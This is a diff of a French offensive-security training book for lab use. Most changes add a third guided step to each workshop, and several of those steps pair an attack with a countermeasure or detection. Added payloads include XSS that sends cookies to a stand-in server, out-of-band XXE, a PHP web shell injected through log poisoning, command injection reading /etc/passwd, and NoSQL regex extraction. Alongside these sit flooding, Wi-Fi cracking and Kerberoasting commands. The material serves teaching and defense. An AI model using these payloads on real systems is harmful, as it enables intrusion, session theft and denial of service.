@@ -576,7 +576,7 @@ a.brand:hover{text-decoration:none}
    DONNÉES — le contenu est ici, l'affichage plus bas.
    fiche : les 13 champs du cahier des charges.
    ========================================================================= */
-const VERSION = "v2.4 — Codex : ateliers enrichis (toutes les fiches ont au moins 3 étapes guidées, labo only)";
+const VERSION = "v2.5 — Codex : chaque atelier a 3 étapes guidées (les 92 fiches), labo only";
 
 const CMD = (s)=>s; // lisibilité
 
@@ -1035,7 +1035,8 @@ const BOOK = {
           tools:["bettercap (module dns.spoof)"],
           steps:[
             {cmd:"set dns.spoof.domains exemple-labo.local; set dns.spoof.address 10.10.10.5", exp:"Indique à bettercap quel domaine usurper et vers quelle IP (le faux serveur, ici une autre VM de labo) rediriger.", expect:"Paramètres acceptés. Rien de visible encore."},
-            {cmd:"dns.spoof on", exp:"Active l'empoisonnement : bettercap répond aux requêtes DNS interceptées pour ce domaine.", expect:"Quand la victime visite exemple-labo.local, elle atterrit sur 10.10.10.5 — ton faux serveur — alors que l'URL affichée n'a pas changé."}
+            {cmd:"dns.spoof on", exp:"Active l'empoisonnement : bettercap répond aux requêtes DNS interceptées pour ce domaine.", expect:"Quand la victime visite exemple-labo.local, elle atterrit sur 10.10.10.5 — ton faux serveur — alors que l'URL affichée n'a pas changé."},
+            {cmd:"# victime : nslookup exemple-labo.local ; puis activer DoH/DNSSEC et refaire", exp:"On confirme l'empoisonnement côté victime, puis on montre ce qui le neutralise.", expect:"Avec le spoof, nslookup renvoie 10.10.10.5 (l'IP pirate). Une fois le DNS chiffré (DoH/DoT) ou DNSSEC en place, la réponse n'est plus falsifiable localement → le spoof échoue."}
           ],
           errors:["Aucune redirection : la victime a mis le domaine en cache (vider son cache DNS) ou utilise DoH/DoT, qui chiffre le DNS et contourne le spoof local — justement une bonne protection.","HTTPS : le navigateur hurle à l'erreur de certificat, car le faux serveur n'a pas le bon certificat. C'est la protection TLS/HSTS qui fonctionne."]
         },
@@ -1110,7 +1111,8 @@ const BOOK = {
           tools:["yersinia","dnsmasq"],
           steps:[
             {cmd:"sudo yersinia -G", exp:"Ouvre yersinia en interface graphique : il sait forger des paquets DHCP (et d'autres protocoles L2) pour la démonstration de starvation.", expect:"L'interface yersinia ; on y choisit l'attaque DHCP « sending DISCOVER packet » pour épuiser le pool (en labo uniquement)."},
-            {cmd:"# dnsmasq minimal en serveur DHCP pirate (fichier de conf dédié)", exp:"On configure dnsmasq pour distribuer une plage d'IP en annonçant Kali comme passerelle et DNS.", expect:"Une VM qui renouvelle son bail reçoit la config piégée : son trafic part vers Kali."}
+            {cmd:"# dnsmasq minimal en serveur DHCP pirate (fichier de conf dédié)", exp:"On configure dnsmasq pour distribuer une plage d'IP en annonçant Kali comme passerelle et DNS.", expect:"Une VM qui renouvelle son bail reçoit la config piégée : son trafic part vers Kali."},
+            {cmd:"ipconfig /all   (sur la VM victime, après ipconfig /renew)", exp:"On vérifie que la victime a reçu la configuration pirate, puis on active la parade.", expect:"La victime affiche Kali comme passerelle/DNS → MITM par DHCP réussi. Avec DHCP snooping activé sur le switch, l'OFFER pirate (port non fiable) est bloqué et la victime garde la vraie config."}
           ],
           errors:["Le vrai serveur répond plus vite : d'où la starvation préalable pour le faire taire.","Rien ne change côté client : il faut qu'il renouvelle son bail (ipconfig /renew en test)."]
         },
@@ -1225,7 +1227,8 @@ const BOOK = {
           tools:["wireshark","navigateur (outils dev)","bettercap"],
           steps:[
             {cmd:"# dans les outils développeur du navigateur : lire document.cookie sur l'appli de labo", exp:"On observe l'identifiant de session (ex. un cookie PHPSESSID / token).", expect:"La valeur du cookie de session. C'est ce que l'attaquant cherche à obtenir par un autre canal (MITM, XSS)."},
-            {cmd:"# rejouer ce cookie dans un autre navigateur / une requête curl", exp:"On présente le même jeton depuis un client vierge pour prouver qu'il suffit à usurper la session.", expect:"L'application te traite comme l'utilisateur connecté, sans redemander de mot de passe : la démonstration que le jeton = l'identité."}
+            {cmd:"# rejouer ce cookie dans un autre navigateur / une requête curl", exp:"On présente le même jeton depuis un client vierge pour prouver qu'il suffit à usurper la session.", expect:"L'application te traite comme l'utilisateur connecté, sans redemander de mot de passe : la démonstration que le jeton = l'identité."},
+            {cmd:"# repasser le cookie en HttpOnly+Secure+SameSite (et lier à l'IP), puis refaire les 2 étapes", exp:"On applique les parades et on vérifie qu'elles cassent le vol et le rejeu.", expect:"document.cookie ne lit plus le jeton (HttpOnly) et le rejeu depuis un autre contexte est refusé (liaison IP, expiration courte) → vol et usurpation échouent."}
           ],
           errors:["Le cookie est marqué HttpOnly : document.cookie ne le lit pas (protection contre le vol par XSS). C'est voulu.","Le cookie est lié à l'IP/au user-agent ou expire vite : le rejeu échoue — autant de bonnes pratiques défensives."]
         },
@@ -1289,7 +1292,8 @@ const BOOK = {
           tools:["hping3","wireshark"],
           steps:[
             {cmd:"sudo hping3 -S -p 80 --flood --rand-source 10.10.10.20", exp:"Envoie des SYN (-S) en continu (--flood) vers le port 80, avec des IP sources aléatoires (--rand-source) pour simuler l'usurpation.", expect:"Sur la VM cible, la file de connexions se remplit ; un navigateur vers son site rame ou échoue. Ctrl+C pour arrêter — la VM doit récupérer en quelques secondes."},
-            {cmd:"# sur la cible : vérifier l'effet puis activer les SYN cookies", exp:"On active la contre-mesure (sysctl net.ipv4.tcp_syncookies=1, souvent déjà par défaut) et on refait le test.", expect:"Avec les SYN cookies actifs, le service tient : c'est la démonstration directe de l'efficacité de la parade."}
+            {cmd:"# sur la cible : vérifier l'effet puis activer les SYN cookies", exp:"On active la contre-mesure (sysctl net.ipv4.tcp_syncookies=1, souvent déjà par défaut) et on refait le test.", expect:"Avec les SYN cookies actifs, le service tient : c'est la démonstration directe de l'efficacité de la parade."},
+            {cmd:"watch -n1 'ss -n state syn-recv | wc -l'   (sur la cible, pendant le flood)", exp:"Côté détection, on quantifie la file de connexions à demi ouvertes.", expect:"Le compteur SYN_RECV explose pendant le flood puis retombe à l'arrêt → c'est l'IOC qu'une supervision surveille (seuil d'alerte sur SYN_RECV)."}
           ],
           errors:["Aucun effet visible : la cible a déjà les SYN cookies actifs (cas par défaut des Linux modernes) — désactive-les en labo pour voir l'attaque, puis réactive.","Ton propre Kali rame : --flood sature aussi ta carte réseau. Normal en labo."]
         },
@@ -1324,7 +1328,8 @@ const BOOK = {
           tools:["hping3","iperf3 (mesure)"],
           steps:[
             {cmd:"sudo hping3 --udp -p 53 --flood 10.10.10.20", exp:"Inonde le port UDP 53 de la cible de labo pour observer la saturation.", expect:"La VM cible voit sa charge réseau monter ; les services ralentissent. L'effet reste limité par ta seule carte réseau — ce qui illustre pourquoi un attaquant a besoin d'amplification ou d'un botnet."},
-            {cmd:"iperf3 -c 10.10.10.20", exp:"Avant/après, on mesure la bande passante disponible vers la cible pour quantifier l'impact.", expect:"Un débit effondré pendant le flood, restauré après : la disponibilité chiffrée."}
+            {cmd:"iperf3 -c 10.10.10.20", exp:"Avant/après, on mesure la bande passante disponible vers la cible pour quantifier l'impact.", expect:"Un débit effondré pendant le flood, restauré après : la disponibilité chiffrée."},
+            {cmd:"# sur la cible : limiter le débit UDP/ICMP (nftables rate limit), puis refaire flood + iperf3", exp:"On teste la parade locale contre un flood mono-source.", expect:"Avec la limitation de débit (ou le port UDP fermé), iperf3 retrouve un débit correct malgré le flood → la parade locale aide. Contre un vrai DDoS volumétrique, seul le filtrage amont suffit."}
           ],
           errors:["Impact faible : normal en DoS mono-source. Le DDoS tire sa force du nombre de sources, pas de la technique.","Pare-feu de la cible qui jette l'ICMP/UDP : bonne configuration défensive."]
         },
@@ -1405,7 +1410,8 @@ const BOOK = {
           tools:["slowhttptest","slowloris (script)"],
           steps:[
             {cmd:"slowhttptest -c 500 -H -i 10 -r 200 -u http://10.10.10.20 -x 24", exp:"Lance 500 connexions (-c) en mode Slowloris (-H, en-têtes lents), envoyant des données toutes les 10 s, vers ton serveur de labo.", expect:"slowhttptest affiche le service passant de « available » à « not available » quand les connexions saturent les threads. Peu de bande passante, gros effet."},
-            {cmd:"# atténuation : placer nginx en reverse proxy / régler les timeouts côté serveur", exp:"On applique la parade (délais d'attente courts, limite de connexions par IP, reverse proxy) et on relance.", expect:"Le service tient : la démonstration que la configuration applicative, pas la bande passante, est la vraie défense ici."}
+            {cmd:"# atténuation : placer nginx en reverse proxy / régler les timeouts côté serveur", exp:"On applique la parade (délais d'attente courts, limite de connexions par IP, reverse proxy) et on relance.", expect:"Le service tient : la démonstration que la configuration applicative, pas la bande passante, est la vraie défense ici."},
+            {cmd:"watch -n1 'ss -tan | grep -c ESTAB'   (sur la cible, pendant Slowloris)", exp:"Côté détection, on observe la signature : beaucoup de connexions ouvertes mais inactives.", expect:"Le nombre de connexions établies grimpe alors que la bande passante reste faible → signature typique du Slowloris, détectable en métrique applicative."}
           ],
           errors:["Aucun effet sur un serveur asynchrone (nginx bien réglé) : c'est voulu, ça montre la bonne architecture.","Timeouts déjà stricts : les connexions lentes sont coupées — exactement la parade recherchée."]
         },
@@ -1510,7 +1516,8 @@ const BOOK = {
           tools:["aireplay-ng","airodump-ng"],
           steps:[
             {cmd:"sudo airodump-ng -c 6 --bssid AA:BB:CC:DD:EE:FF -w capture wlan0mon", exp:"Écoute le canal 6 et ton AP (BSSID), enregistre dans capture, et affiche les clients connectés.", expect:"La liste des clients (STATION) de ton AP. En haut à droite, « WPA handshake » apparaîtra une fois capturé."},
-            {cmd:"sudo aireplay-ng --deauth 5 -a AA:BB:CC:DD:EE:FF -c 11:22:33:44:55:66 wlan0mon", exp:"Envoie 5 trames de deauth à ton client de test (-c) de la part de ton AP (-a).", expect:"Le client se déconnecte brièvement puis se reconnecte ; airodump-ng capture alors le handshake. Avec 802.11w actif, la deauth est ignorée — la parade en action."}
+            {cmd:"sudo aireplay-ng --deauth 5 -a AA:BB:CC:DD:EE:FF -c 11:22:33:44:55:66 wlan0mon", exp:"Envoie 5 trames de deauth à ton client de test (-c) de la part de ton AP (-a).", expect:"Le client se déconnecte brièvement puis se reconnecte ; airodump-ng capture alors le handshake. Avec 802.11w actif, la deauth est ignorée — la parade en action."},
+            {cmd:"aircrack-ng -w wordlist.txt capture.cap", exp:"Hors ligne, on tente de retrouver TA passphrase de test à partir du handshake capturé.", expect:"Si la passphrase est dans le dictionnaire, aircrack-ng la sort → d'où l'intérêt d'une PSK longue et aléatoire. Avec WPA3 (SAE), cette attaque hors-ligne ne fonctionne plus."}
           ],
           errors:["Aucun effet : 802.11w/PMF est actif (bonne configuration), ou mauvais canal/BSSID.","Pas de handshake malgré la reconnexion : relancer, ou cibler un client réellement présent."]
         },
@@ -1584,7 +1591,8 @@ const BOOK = {
           tools:["wash","reaver","bully"],
           steps:[
             {cmd:"sudo wash -i wlan0mon", exp:"Liste les AP à portée qui ont WPS activé et indique s'ils semblent verrouillés.", expect:"Ton AP de test apparaît avec WPS. S'il est « locked », l'AP se protège après trop d'essais (bonne réaction)."},
-            {cmd:"sudo reaver -i wlan0mon -b AA:BB:CC:DD:EE:FF -K 1 -vv", exp:"Tente d'abord Pixie Dust (-K 1) contre ton AP ; à défaut, bascule sur le bruteforce du PIN.", expect:"Si la puce est vulnérable, reaver sort le PIN et la PSK en quelques secondes. Sinon, le bruteforce prend des heures — et l'AP durci se verrouille."}
+            {cmd:"sudo reaver -i wlan0mon -b AA:BB:CC:DD:EE:FF -K 1 -vv", exp:"Tente d'abord Pixie Dust (-K 1) contre ton AP ; à défaut, bascule sur le bruteforce du PIN.", expect:"Si la puce est vulnérable, reaver sort le PIN et la PSK en quelques secondes. Sinon, le bruteforce prend des heures — et l'AP durci se verrouille."},
+            {cmd:"# sur l'AP : désactiver WPS, puis  sudo wash -i wlan0mon", exp:"On applique la parade et on vérifie son effet.", expect:"Ton AP n'apparaît plus dans wash : sans WPS, ni Pixie Dust ni bruteforce du PIN ne sont possibles. Couper WPS est la seule vraie défense."}
           ],
           errors:["WPS « locked » : l'AP se protège après des échecs (temporisation) — comportement défensif correct.","Pixie Dust échoue : puce non vulnérable ; seul le bruteforce lent reste, souvent contré par le verrouillage."]
         },
@@ -1733,7 +1741,8 @@ const BOOK = {
           tools:["navigateur","Burp Suite"],
           steps:[
             {cmd:"127.0.0.1; whoami", exp:"Le point-virgule termine le ping et enchaîne whoami.", expect:"La sortie du ping PUIS le nom de l'utilisateur du service web (ex. www-data) : l'injection est confirmée."},
-            {cmd:"127.0.0.1 && cat /etc/passwd", exp:"Exécute cat seulement si le ping réussit, et lit le fichier des comptes.", expect:"Le contenu de /etc/passwd s'affiche : lecture de fichiers serveur obtenue."}
+            {cmd:"127.0.0.1 && cat /etc/passwd", exp:"Exécute cat seulement si le ping réussit, et lit le fichier des comptes.", expect:"Le contenu de /etc/passwd s'affiche : lecture de fichiers serveur obtenue."},
+            {cmd:"127.0.0.1 & sleep 5", exp:"Injection aveugle : quand aucune sortie n'est renvoyée, on confirme l'exécution par un délai mesurable.", expect:"La page met ~5 s de plus à répondre → exécution confirmée même sans sortie visible. Parade : ne jamais passer d'entrée au shell (API dédiée, liste blanche d'arguments)."}
           ],
           errors:["Filtrage de ; et | : essayer d'autres séparateurs (nouvelle ligne, $(...)) — ou monter le niveau DVWA pour voir une vraie parade.","Rien en sortie : l'exécution est peut-être aveugle (comme la SQLi aveugle) — tester par temporisation ou requête sortante."]
         },
@@ -1769,7 +1778,8 @@ const BOOK = {
           tools:["Burp Suite"],
           steps:[
             {cmd:"<?xml version=\"1.0\"?><!DOCTYPE r [<!ENTITY xxe SYSTEM \"file:///etc/passwd\">]><r>&xxe;</r>", exp:"Déclare une entité externe lisant /etc/passwd et l'insère dans l'élément renvoyé.", expect:"Si l'analyseur est vulnérable, le contenu de /etc/passwd apparaît dans la réponse. Sinon (configuration durcie), l'entité est ignorée ou rejetée."},
-            {cmd:"<!ENTITY xxe SYSTEM \"http://10.10.10.5:8080/\">", exp:"Variante SSRF : l'entité pointe vers un service interne pour faire émettre une requête au serveur.", expect:"Le serveur contacte la ressource interne — base d'un pivot SSRF (→ Ch. 6)."}
+            {cmd:"<!ENTITY xxe SYSTEM \"http://10.10.10.5:8080/\">", exp:"Variante SSRF : l'entité pointe vers un service interne pour faire émettre une requête au serveur.", expect:"Le serveur contacte la ressource interne — base d'un pivot SSRF (→ Ch. 6)."},
+            {cmd:"<!ENTITY % x SYSTEM \"http://TON-OAST-DE-LABO/\">   (XXE out-of-band)", exp:"Quand la réponse ne renvoie rien, on exfiltre vers un serveur qu'on contrôle en labo (OAST/Collaborator).", expect:"Ton serveur d'écoute reçoit la requête du parseur → XXE aveugle confirmée. Parade : désactiver la résolution des entités externes et des DOCTYPE dans la bibliothèque XML."}
           ],
           errors:["Aucune résolution : l'analyseur a désactivé les entités externes (bonne configuration par défaut des bibliothèques récentes).","Sortie non renvoyée : tenter l'XXE « out-of-band » (l'entité fait sortir la donnée vers un serveur qu'on contrôle en labo)."]
         },
@@ -1808,7 +1818,8 @@ const BOOK = {
           tools:["Burp Suite"],
           steps:[
             {cmd:"login: {\"username\":\"admin\",\"password\":{\"$ne\":null}}", exp:"En NoSQL, remplacer le mot de passe par l'opérateur $ne (différent de null) rend la condition toujours vraie.", expect:"Connexion en tant qu'admin sans connaître le mot de passe, si l'entrée est injectée telle quelle dans la requête Mongo."},
-            {cmd:"LDAP login: user = *)(uid=*))(|(uid=*", exp:"Détourne le filtre LDAP pour qu'il corresponde à toutes les entrées.", expect:"Contournement du filtre d'authentification si l'entrée n'est pas échappée."}
+            {cmd:"LDAP login: user = *)(uid=*))(|(uid=*", exp:"Détourne le filtre LDAP pour qu'il corresponde à toutes les entrées.", expect:"Contournement du filtre d'authentification si l'entrée n'est pas échappée."},
+            {cmd:"password[$regex]=^a   puis ^b, ^c…   (NoSQL aveugle)", exp:"Extraction caractère par caractère : on devine le secret selon que la connexion réussit ou non.", expect:"Chaque préfixe accepté révèle la lettre suivante → le mot de passe se reconstruit. Parade : typage strict (un mot de passe est une chaîne, jamais un objet/opérateur) et requêtes paramétrées."}
           ],
           errors:["L'entrée est traitée comme une chaîne littérale : l'appli échappe/paramètre correctement (bonne pratique).","Backend mal identifié : adapter la syntaxe (Mongo ≠ LDAP ≠ SQL)."]
         },
@@ -1875,7 +1886,8 @@ const BOOK = {
           tools:["navigateur","Burp Suite"],
           steps:[
             {cmd:"<script>alert(document.domain)<\\/script>", exp:"Charge de confirmation classique : si l'alerte s'affiche avec le domaine du site, le script s'exécute dans son contexte.", expect:"Une boîte d'alerte affichant le domaine : XSS confirmée. (On n'en reste qu'à la preuve inoffensive.)"},
-            {cmd:"<img src=x onerror=\"fetch('/profil')\">", exp:"Démontre qu'un script injecté peut déclencher des requêtes authentifiées au nom de la victime.", expect:"Le navigateur de la victime émet la requête avec ses cookies : c'est ce mécanisme qui permet vol de session et actions forcées. HttpOnly empêche la lecture directe du cookie."}
+            {cmd:"<img src=x onerror=\"fetch('/profil')\">", exp:"Démontre qu'un script injecté peut déclencher des requêtes authentifiées au nom de la victime.", expect:"Le navigateur de la victime émet la requête avec ses cookies : c'est ce mécanisme qui permet vol de session et actions forcées. HttpOnly empêche la lecture directe du cookie."},
+            {cmd:"<script>new Image().src='http://TON-SERVEUR-LABO/c='+document.cookie<\\/script>", exp:"En labo, on montre l'exfiltration du cookie vers un serveur qu'on contrôle (cookie non HttpOnly).", expect:"Ton serveur reçoit le cookie → vol de session. Si le cookie est HttpOnly, document.cookie est vide ; une CSP stricte bloque le script inline. Les deux parades neutralisent l'attaque."}
           ],
           errors:["La charge s'affiche en texte : le site échappe correctement (bonne pratique) — monte le niveau DVWA pour voir des filtres contournables.","Bloquée par la CSP : une Content-Security-Policy stricte empêche l'exécution de scripts inline — la parade moderne en action."]
         },
@@ -1951,7 +1963,8 @@ const BOOK = {
           tools:["Burp Suite"],
           steps:[
             {cmd:"stockCheckUrl=http://localhost/admin", exp:"On remplace une URL légitime par une ressource interne pour voir si le serveur la récupère.", expect:"Si la réponse interne revient, le serveur a bien fait la requête à notre place : SSRF confirmé, accès à une zone normalement interne."},
-            {cmd:"url=http://169.254.169.254/latest/meta-data/", exp:"Vise l'endpoint de métadonnées cloud (illustration ; en labo, un service interne équivalent).", expect:"Sur une instance cloud mal protégée, exposition de métadonnées, voire d'identifiants. C'est le scénario qui transforme un SSRF en compromission cloud."}
+            {cmd:"url=http://169.254.169.254/latest/meta-data/", exp:"Vise l'endpoint de métadonnées cloud (illustration ; en labo, un service interne équivalent).", expect:"Sur une instance cloud mal protégée, exposition de métadonnées, voire d'identifiants. C'est le scénario qui transforme un SSRF en compromission cloud."},
+            {cmd:"url=http://127.0.0.1:FUZZ/   (balayage de ports internes)", exp:"On fait varier le port pour cartographier les services internes via les écarts de réponse/délai.", expect:"Les ports ouverts répondent différemment (contenu ou temps) → scan du réseau interne par SSRF. Parade : liste blanche de destinations, blocage des IP privées, IMDSv2."}
           ],
           errors:["Requête bloquée : liste blanche de domaines ou filtrage des IP privées (bonne configuration).","Aveugle : pas de réponse affichée — recourir à un canal out-of-band (le serveur contacte une ressource qu'on contrôle en labo)."]
         },
@@ -1991,7 +2004,8 @@ const BOOK = {
           tools:["navigateur","Burp Suite"],
           steps:[
             {cmd:"?page=../../../../etc/passwd", exp:"Remonte l'arborescence pour atteindre le fichier des comptes hors du dossier des pages.", expect:"Le contenu de /etc/passwd s'affiche : traversée/LFI confirmée."},
-            {cmd:"?page=php://filter/convert.base64-encode/resource=config", exp:"Wrapper PHP pour récupérer le code source (encodé) d'un fichier au lieu de l'exécuter.", expect:"Le source du fichier de config en base64 : on récupère des secrets applicatifs. (Illustratif du risque LFI.)"}
+            {cmd:"?page=php://filter/convert.base64-encode/resource=config", exp:"Wrapper PHP pour récupérer le code source (encodé) d'un fichier au lieu de l'exécuter.", expect:"Le source du fichier de config en base64 : on récupère des secrets applicatifs. (Illustratif du risque LFI.)"},
+            {cmd:"?page=/var/log/apache2/access.log   (après User-Agent: <?php system($_GET['c']); ?>)", exp:"Log poisoning : on empoisonne un journal puis on l'inclut pour exécuter du code.", expect:"En DVWA, la commande passée via ?c=id s'exécute → la LFI devient une RCE. Parade : mappage en liste blanche, jamais de chemin construit depuis l'entrée."}
           ],
           errors:["../ filtré : essayer encodage (%2e%2e%2f) ou variantes — ou monter le niveau DVWA pour voir une parade solide (chemin en liste blanche).","RFI qui échoue : allow_url_include est désactivé (bonne configuration par défaut)."]
         },
@@ -2026,7 +2040,8 @@ const BOOK = {
           tools:["navigateur","Burp Suite"],
           steps:[
             {cmd:"GET /api/basket/1  →  GET /api/basket/2", exp:"Avec le compte dont le panier est #1, on demande le panier #2 (celui d'un autre).", expect:"Si le panier d'autrui s'affiche, c'est un IDOR : le serveur n'a pas vérifié la propriété de l'objet."},
-            {cmd:"accès direct à /administration sans être admin", exp:"Forced browsing : tenter une URL d'administration en simple utilisateur.", expect:"Si la page s'affiche, le contrôle d'accès côté serveur manque (il ne suffit pas de cacher le lien dans l'UI)."}
+            {cmd:"accès direct à /administration sans être admin", exp:"Forced browsing : tenter une URL d'administration en simple utilisateur.", expect:"Si la page s'affiche, le contrôle d'accès côté serveur manque (il ne suffit pas de cacher le lien dans l'UI)."},
+            {cmd:"ffuf -w ids.txt -u 'http://cible/api/basket/FUZZ' -mc 200", exp:"On automatise l'énumération des id pour mesurer l'ampleur de la fuite.", expect:"Tous les paniers accessibles ressortent en 200 → l'IDOR touche tout le monde, pas un cas isolé. Parade : vérifier la propriété de l'objet à chaque accès, côté serveur."}
           ],
           errors:["403/404 renvoyé : le contrôle d'accès est correctement appliqué côté serveur (bonne pratique).","Identifiants non devinables (UUID) : rend l'IDOR plus dur, mais ne remplace PAS la vérification d'autorisation."]
         },
@@ -2279,7 +2294,8 @@ const BOOK = {
           tools:["Burp Suite","Postman"],
           steps:[
             {cmd:"GET /api/users/{mon_id}  →  GET /api/users/{autre_id}", exp:"BOLA : on demande l'objet d'un autre utilisateur en changeant l'id.", expect:"Si les données d'autrui reviennent, c'est BOLA (API1) : l'autorisation objet n'est pas vérifiée côté serveur."},
-            {cmd:"PATCH /api/users/{mon_id}   corps: {\"role\":\"admin\"}", exp:"Mass assignment : on ajoute un champ sensible non prévu dans le formulaire.", expect:"Si le rôle passe à admin, l'API lie aveuglément les champs d'entrée à l'objet — élévation de privilège."}
+            {cmd:"PATCH /api/users/{mon_id}   corps: {\"role\":\"admin\"}", exp:"Mass assignment : on ajoute un champ sensible non prévu dans le formulaire.", expect:"Si le rôle passe à admin, l'API lie aveuglément les champs d'entrée à l'objet — élévation de privilège."},
+            {cmd:"POST /api/admin/promote   (depuis un compte standard)  — BFLA", exp:"BFLA (API5) : appeler une fonction réservée aux admins avec un compte ordinaire.", expect:"Si la fonction s'exécute, l'autorisation au niveau fonction manque. Parade : contrôle d'accès par fonction côté serveur + rate limiting contre l'abus de volume."}
           ],
           errors:["403 sur l'objet/fonction d'autrui : autorisation correctement vérifiée (bonne pratique).","Champ role ignoré : l'API utilise une liste blanche de champs autorisés (bonne pratique)."]
         },
@@ -2314,7 +2330,8 @@ const BOOK = {
           tools:["dig","subfinder","outils de détection (subjack, nuclei)"],
           steps:[
             {cmd:"dig CNAME promo.mondomaine-test.com +short", exp:"Vérifie vers quel service externe pointe le sous-domaine.", expect:"Un CNAME vers un service tiers (ex. un hébergement de pages). S'il est résilié, une page d'erreur « domaine non configuré » apparaît — signe d'un enregistrement détournable."},
-            {cmd:"# détection en masse : subjack / nuclei (templates takeover) sur SES sous-domaines", exp:"Automatise la recherche d'empreintes de services « non réclamés » sur une liste de sous-domaines.", expect:"Les sous-domaines vulnérables ressortent avec le service concerné. En défense, c'est l'outil pour auditer son propre périmètre."}
+            {cmd:"# détection en masse : subjack / nuclei (templates takeover) sur SES sous-domaines", exp:"Automatise la recherche d'empreintes de services « non réclamés » sur une liste de sous-domaines.", expect:"Les sous-domaines vulnérables ressortent avec le service concerné. En défense, c'est l'outil pour auditer son propre périmètre."},
+            {cmd:"# en labo : réclamer le service pointé par TON CNAME pendant, puis servir une page", exp:"Sur tes propres domaines, on prouve la prise de contrôle en réclamant le service non réclamé.", expect:"Ta page s'affiche sous le sous-domaine légitime → takeover démontré. Parade : supprimer l'enregistrement DNS AVANT de résilier le service (ordre de retrait)."}
           ],
           errors:["Faux positif : le service répond une erreur générique sans être réclamable — vérifier l'empreinte exacte.","Ne jamais tester sur les domaines d'un tiers : rester sur les siens ou un programme de bug bounty au scope explicite."]
         },
@@ -2380,7 +2397,8 @@ const BOOK = {
           tools:["hydra","wfuzz","Burp Intruder"],
           steps:[
             {cmd:"hydra -l msfadmin -P /usr/share/wordlists/rockyou.txt ssh://10.10.10.10", exp:"Teste le compte msfadmin contre le SSH de la cible de labo avec la wordlist rockyou.", expect:"hydra signale un couple valide s'il est dans la liste. Lent, et chaque essai est journalisé côté cible — démonstration de pourquoi l'online est bruyant."},
-            {cmd:"# DVWA Brute Force : Burp Intruder sur le paramètre password", exp:"On automatise côté web avec Burp Intruder, en observant la réponse qui distingue succès/échec.", expect:"La réponse de taille différente trahit le bon mot de passe. Sur un site durci : verrouillage/CAPTCHA/limitation après quelques essais."}
+            {cmd:"# DVWA Brute Force : Burp Intruder sur le paramètre password", exp:"On automatise côté web avec Burp Intruder, en observant la réponse qui distingue succès/échec.", expect:"La réponse de taille différente trahit le bon mot de passe. Sur un site durci : verrouillage/CAPTCHA/limitation après quelques essais."},
+            {cmd:"# cible : activer fail2ban + verrouillage après 5 échecs, puis relancer hydra", exp:"On applique les parades et on vérifie qu'elles cassent l'attaque en ligne.", expect:"L'IP est bannie et/ou le compte verrouillé après quelques essais → hydra n'avance plus. Le bruteforce en ligne ne passe pas face à lockout + fail2ban + MFA."}
           ],
           errors:["Compte verrouillé après quelques essais : c'est la bonne défense (lockout) — passe au spraying pour l'éviter, ou au hors ligne.","hydra très lent : normal en ligne ; d'où l'intérêt du cassage hors ligne quand on a un hash."]
         },
@@ -2419,7 +2437,8 @@ const BOOK = {
           tools:["Burp Intruder","scripts (en labo)"],
           steps:[
             {cmd:"# spraying : 1 mot de passe (ex. Printemps2026!) × liste de comptes, 1 essai/compte", exp:"On teste le même mot de passe probable sur chaque compte, un essai à la fois, pour rester sous le verrouillage.", expect:"Un ou deux comptes au mot de passe faible tombent, sans déclencher de lockout. C'est ce qui rend le spraying redoutable en entreprise."},
-            {cmd:"# stuffing : rejouer des couples connus contre le service", exp:"On illustre le rejeu de couples fuités (en labo, des comptes volontairement réutilisés).", expect:"Les comptes qui réutilisent un mot de passe exposé ailleurs se connectent — d'où l'importance de l'unicité et du MFA."}
+            {cmd:"# stuffing : rejouer des couples connus contre le service", exp:"On illustre le rejeu de couples fuités (en labo, des comptes volontairement réutilisés).", expect:"Les comptes qui réutilisent un mot de passe exposé ailleurs se connectent — d'où l'importance de l'unicité et du MFA."},
+            {cmd:"# défense : corréler « 1 mot de passe → N comptes » à l'échelle de l'org + imposer le MFA", exp:"On se place côté détection/parade, là où le spraying se voit vraiment.", expect:"La corrélation org-wide repère le même mot de passe testé sur beaucoup de comptes (invisible compte par compte), et le MFA rend le mot de passe seul insuffisant → spraying et stuffing neutralisés."}
           ],
           errors:["Spraying détecté : certaines solutions corrèlent 'un même mot de passe sur beaucoup de comptes' — bonne détection comportementale.","Stuffing bloqué par MFA : le mot de passe correct ne suffit pas (la parade clé)."]
         },
@@ -2566,7 +2585,8 @@ const BOOK = {
           tools:["Impacket (GetUserSPNs)","Rubeus","hashcat"],
           steps:[
             {cmd:"GetUserSPNs.py domaine.local/user:MotDePasse -dc-ip 10.10.10.2 -request", exp:"Liste les comptes de service (SPN) et demande leurs TGS, au format cassable par hashcat.", expect:"Des hash Kerberos 'krb5tgs' pour les comptes de service. Les comptes à chiffrement RC4 sortent prêts à casser."},
-            {cmd:"hashcat -m 13100 kerb_hashes.txt rockyou.txt", exp:"Casse les TGS (-m 13100 = Kerberos 5 TGS-REP etype 23) hors ligne.", expect:"Les comptes de service au mot de passe faible révèlent leur mot de passe en clair. Un mot de passe long (ou un gMSA) résiste."}
+            {cmd:"hashcat -m 13100 kerb_hashes.txt rockyou.txt", exp:"Casse les TGS (-m 13100 = Kerberos 5 TGS-REP etype 23) hors ligne.", expect:"Les comptes de service au mot de passe faible révèlent leur mot de passe en clair. Un mot de passe long (ou un gMSA) résiste."},
+            {cmd:"# défense : désactiver RC4 (forcer AES) + comptes gMSA, puis surveiller l'Event 4769 RC4", exp:"On applique les parades et on cible la détection.", expect:"Sans RC4 et avec des gMSA (mots de passe longs gérés), les TGS ne se cassent plus ; une rafale de 4769 en RC4 depuis un compte unique déclenche l'alerte."}
           ],
           errors:["Aucun SPN 'roastable' : peu de comptes de service, ou tous en AES (RC4 désactivé) — bonne configuration défensive.","Cassage sans succès : mots de passe forts / comptes de service gérés (gMSA) — exactement la parade."]
         },
@@ -2600,7 +2620,8 @@ const BOOK = {
           tools:["Impacket (GetNPUsers)","Rubeus","hashcat"],
           steps:[
             {cmd:"GetNPUsers.py domaine.local/ -usersfile users.txt -dc-ip 10.10.10.2 -no-pass", exp:"Teste une liste de comptes et récupère l'AS-REP de ceux sans pré-auth, sans mot de passe (-no-pass).", expect:"Des hash 'krb5asrep' pour les comptes vulnérables. Si aucun ne sort, la pré-auth est partout active — bonne configuration."},
-            {cmd:"hashcat -m 18200 asrep_hashes.txt rockyou.txt", exp:"Casse les AS-REP (-m 18200) hors ligne.", expect:"Mots de passe des comptes mal configurés révélés si faibles."}
+            {cmd:"hashcat -m 18200 asrep_hashes.txt rockyou.txt", exp:"Casse les AS-REP (-m 18200) hors ligne.", expect:"Mots de passe des comptes mal configurés révélés si faibles."},
